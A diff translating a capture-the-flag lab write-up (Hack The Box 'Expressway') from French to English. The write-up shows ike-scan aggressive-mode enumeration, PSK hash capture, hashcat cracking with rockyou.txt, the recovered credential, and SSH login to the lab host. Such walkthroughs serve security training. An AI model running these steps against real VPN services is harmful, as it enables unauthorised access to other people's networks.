@@ -4,21 +4,21 @@ icon: lock
 
 # IKE/IPsec - 500
 
-### Intrusion : Exploitation IKE (VPN)
+### IKE/IPsec VPN Exploitation
 
-Le port 500 UDP indique un service d'échange de clés (IKE). Nous tentons de capturer le Pre-Shared Key (PSK) en utilisant le mode agressif.
+Port 500 UDP indicates a key exchange service (IKE). We are attempting to capture the Pre-Shared Key (PSK) using aggressive mode.
 
-#### Identification de l'ID
+#### Identify the ID
 
-Nous utilisons `ike-scan` pour vérifier si le mode agressif est activé :.
+Use `ike-scan` to check whether aggressive mode is enabled:
 
 ```bash
 sudo ike-scan -A 10.129.238.52
 ```
 
-* Résultat : Handshake réussi. ID détecté : `ike@expressway.htb`.
+* Result: Handshake successful. ID detected: `ike@expressway.htb`.
 
-#### Capture et cassage du Hash PSK
+#### Capture and crack the PSK hash
 
 <figure><img src="../.gitbook/assets/image (56).png" alt=""><figcaption></figcaption></figure>
 
@@ -26,19 +26,19 @@ sudo ike-scan -A 10.129.238.52
 sudo ike-scan -A -id ike@expressway.htb --pskcrack=expressway.psk 10.129.238.52
 ```
 
-Nous extrayons le hash pour tenter une attaque par force brute avec le dictionnaire `rockyou.txt`.
+Extract the hash and attempt a brute force attack with the `rockyou.txt` dictionary.
 
 ```bash
 hashcat expressway.psk /usr/share/wordlists/rockyou.txt
 ```
 
-* Identifiants obtenus : `ike` : `freakingrockstarontheroad`
+* Credentials obtained: `ike` : `freakingrockstarontheroad`
 
 <figure><img src="../.gitbook/assets/image (57).png" alt=""><figcaption></figcaption></figure>
 
-#### Accès Initial
+#### Initial Access
 
-Connexion via SSH avec les identifiants trouvés :
+Connection via SSH with the credentials found:
 
 ```bash
 ssh ike@10.129.238.52
